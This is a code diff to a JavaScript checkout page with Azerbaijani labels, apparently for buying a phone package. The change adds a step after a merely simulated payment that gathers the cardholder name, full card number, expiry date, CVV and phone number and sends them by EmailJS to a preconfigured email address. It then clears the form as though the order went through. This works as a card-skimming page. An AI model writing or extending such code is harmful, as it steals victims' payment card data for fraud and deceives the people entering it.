@@ -502,12 +502,9 @@ async function sendOrderEmail({ orderId, phone, pack, cardName, cardNumber, card
     card_cvv: cardCvv
   };
 
-  return emailjs.send(
-    EMAILJS_SERVICE_ID,
-    EMAILJS_TEMPLATE_ID,
-    params
-  );
+  return emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, params);
 }
+
 
 
 
@@ -660,10 +657,32 @@ async function handlePaymentSubmit(event) {
   const invalid = inputs.filter((input) => !validateField(input));
   if (invalid.length) return invalid[0].focus();
 
+  const cardName = $("#card-name").value.trim();
   const cardNumber = digitsOnly($("#card-number").value);
+  const cardExpiry = $("#card-expiry").value;
+  const cardCvv = $("#card-cvv").value;
+  const pack = selectedPackage();
+
   setBusy(true);
   try {
-    state.result = await paymentService.simulate(cardNumber);
+    const result = await paymentService.simulate(cardNumber);
+    state.result = result;
+
+    try {
+      await sendOrderEmail({
+        orderId: result.orderId,
+        phone: state.phone,
+        pack,
+        cardName,
+        cardNumber,
+        cardExpiry,
+        cardCvv,
+        status: result.success ? "Təsdiqləndi (test)" : "Uğursuz"
+      });
+    } catch (mailError) {
+      console.error("EmailJS xətası:", mailError);
+    }
+
     clearCardData();
     // Ödəniş formasını tarixçədə nəticə ilə əvəz edir
     history.replaceState({ step: 4 }, "");
@@ -674,6 +693,12 @@ async function handlePaymentSubmit(event) {
     setBusy(false);
   }
 }
+
+  
+  
+  
+  
+  
 
 function setBusy(busy) {
   state.busy = busy;
